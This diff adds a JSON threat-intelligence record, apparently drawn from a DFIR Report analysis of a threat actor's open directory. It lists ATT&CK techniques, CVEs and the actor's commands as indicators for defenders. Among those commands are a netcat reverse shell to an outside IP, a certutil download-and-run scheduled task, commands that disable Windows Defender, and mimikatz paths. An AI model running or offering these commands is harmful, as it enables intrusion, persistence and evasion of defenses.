@@ -1,0 +1,424 @@
+{
+ "id": "2023-12-18-dfir-report-lets-opendir-some-presents-an-analysis-of-a-persistent-actors",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "Lets Open(Dir) Some Presents: An Analysis of a Persistent Actor’s Activity",
+ "url": "https://thedfirreport.com/2023/12/18/lets-opendir-some-presents-an-analysis-of-a-persistent-actors-activity/",
+ "published": "2023-12-18",
+ "summary": "This report is a little different than our typical content. We were able to analyze data from a perspective we typically don’t get to see… a threat actor’s host! In early November, we came across an open directory that included more than a year of historical threat actor activity. By analyzing tools, logs and artifacts […]",
+ "techniques": [
+  "T1595.001",
+  "T1595.002",
+  "T1595.003",
+  "T1596",
+  "T1190",
+  "T1059.003",
+  "T1059.001",
+  "T1204.002",
+  "T1505.003",
+  "T1569.002",
+  "T1053.005",
+  "T1546.004",
+  "T1548",
+  "T1068",
+  "T1562.001",
+  "T1036",
+  "T1036.004",
+  "T1003.002",
+  "T1003.003",
+  "T1003.006",
+  "T1558.001",
+  "T1552.001",
+  "T1552.004",
+  "T1087.001",
+  "T1087.002",
+  "T1615",
+  "T1083",
+  "T1069.001",
+  "T1069.002",
+  "T1016",
+  "T1082",
+  "T1033",
+  "T1572",
+  "T1090.003",
+  "T1583.001",
+  "T1081",
+  "T1071.001",
+  "T1041",
+  "T1496"
+ ],
+ "cves": [
+  "CVE-2022-42475",
+  "CVE-2021-26855",
+  "CVE-2021-27065",
+  "CVE-2019-11043",
+  "CVE-2021-21972",
+  "CVE-2020-14882",
+  "CVE-2023-25157",
+  "CVE-2023-2982",
+  "CVE-2019-9978",
+  "CVE-2017-5638",
+  "CVE-2020-1938",
+  "CVE-2017-9841",
+  "CVE-2015-5317",
+  "CVE-2016-3427",
+  "CVE-2016-8735",
+  "CVE-2018-10900",
+  "CVE-2019-13272",
+  "CVE-2021-4034"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"AS142501\" |httpx --status-code --tech-detect -o 142501",
+   "program": "echo",
+   "section": "Reconnaissance"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"AS55566\" |httpx --status-code --tech-detect -o 55566.txt",
+   "program": "echo",
+   "section": "Reconnaissance"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"AS17813\" |httpx --status-code --tech-detect -o 17813.TXT",
+   "program": "echo",
+   "section": "Reconnaissance"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo \"AS4758\" |httpx --status-code --tech-detect -proxy socks5://localhost:1080 -o AS4748",
+   "program": "echo",
+   "section": "Reconnaissance"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "sc create winmo displayname=discord binpath=C:\\programdata\\mdsn\\svchost.exe start=auto",
+   "program": "sc.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\Software\\svchost.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /create /RL HIGHEST /RU \"NT AUTHORITY\\SYSTEM\" /sc minute /mo 30 /tn \"schdsWin\" /tr \"cmd.exe /C certutil.exe -urlcache -f http://192.169.6.122:6770/svchost.exe %systemdrive%\\\\Windows\\\\Temp\\\\svchost.exe & %systemdrive%\\\\Windows\\\\Temp\\\\svchost.exe\"",
+   "program": "schtasks.exe",
+   "section": "Privilege Escalation"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /run /TN \"schdsWin\"",
+   "program": "schtasks.exe",
+   "section": "Privilege Escalation"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Set-MpPreference -DisableScriptScanning $True",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Add-MpPreference -ExclusionPath \"C:\\Windows\\Temp\"",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -c iex(Set-MpPreference -DisableRealtimeMonitoring $true)",
+   "program": "powershell.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Set-MpPreference -ExclusionProcess \"explorer.exe\", \"cmd.exe\", \"powershell.exe\"",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "REG QUERY HKEY_LOCAL_MACHINE\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection /v EnableLUA",
+   "program": "reg.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "New-ItemProperty -Path \"HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\" -Name DisableAntiSpyware -Value 1 -PropertyType DWORD -Force",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Find-InterestingDomainShareFile -Include *passwords*",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "certutil.exe -urlcache -split -f https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1 powershellintelmodule.ps1",
+   "program": "certutil.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-DomainPolicy | Select-Object -ExpandProperty SystemAccess",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-DomainPolicy | Select-Object -ExpandProperty KerberosPolicy",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-DomainController -Domain <domain>",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-DomainUser | Out-File -FilePath .\\DomainUsers.txt",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-DomainUser -Identity Administrator -Properties DisplayName, MemberOf | Format-List",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Find-DomainUserLocation -Domain Exchange | Select-Object UserName, SessionFromName",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-DomainComputer -Properties OperatingSystem, Name, DnsHostName | Sort-Object -Property DnsHostName",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-DomainComputer -Ping -Properties OperatingSystem, Name, DnsHostName | Sort-Object -Property DnsHostName",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-DomainGroup | Out-File -FilePath .\\intelwind.txt",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-DomainGPOLocalGroup | Select-Object GPODisplayName, GroupName",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-ADUser -Filter {ServicePrincipalName -ne \"$null\"} -Properties ServicePrincipalName",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-NetLocalGroupMember -GroupName Administrators | Select-Object MemberName, IsGroup, IsDomain",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-DomainGPO -Properties DisplayName | Sort-Object -Property DisplayName",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-DomainOU -Properties Name | Sort-Object -Property Name",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-DomaiObjectAcl -Identity ExchangeAD -ResolveGUIDs",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Find-InterestingDomainAcl -ResolveGUIDs",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo %logonserver%",
+   "program": "echo",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg query \"HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Exclusions\" /s",
+   "program": "reg.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -c Invoke-adPEAS",
+   "program": "powershell.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -c Get-Service",
+   "program": "powershell.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -c (Get-WMIObject -class Win32_ComputerSystem)",
+   "program": "powershell.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -c Get-Domain",
+   "program": "powershell.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -c echo %UERNAME%",
+   "program": "powershell.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe -c (Get-Domain)",
+   "program": "powershell.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -c (Invoke-adPEAS -Domain REDACTED.local)",
+   "program": "powershell.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -c (Get-WMIObject)",
+   "program": "powershell.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group Domain Admins /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "echo %user%",
+   "program": "echo",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "nc -e /bin/bash 104.200.67.3 1608 2> /dev/null",
+   "program": "nc",
+   "section": "Command and Control"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "ssh -N -D 1080 proxyuser@103.174.104.51",
+   "program": "ssh.exe",
+   "section": "Infrastructure"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "ssh -N -D 1080 user1@103.174.104.51 -p 1080",
+   "program": "ssh.exe",
+   "section": "Infrastructure"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "ssh -N -D 1080 pareshraval-vpnjantit.com@43.230.203.164",
+   "program": "ssh.exe",
+   "section": "Infrastructure"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\Windows\\Temp\\svchost.exe",
+   "section": "Atomic"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\Software\\cmd.exe",
+   "section": "Atomic"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\Mozrilla\\bare.exe",
+   "section": "Atomic"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "C:\\ProgramData\\Mozrilla\\adminlevel\\svchost.exe",
+   "section": "Atomic"
+  },
+  {
+   "kind": "file",
+   "platform": "windows",
+   "raw": "c:\\ProgramData\\Software\\mimikatz.exe",
+   "section": "Atomic"
+  }
+ ]
+}
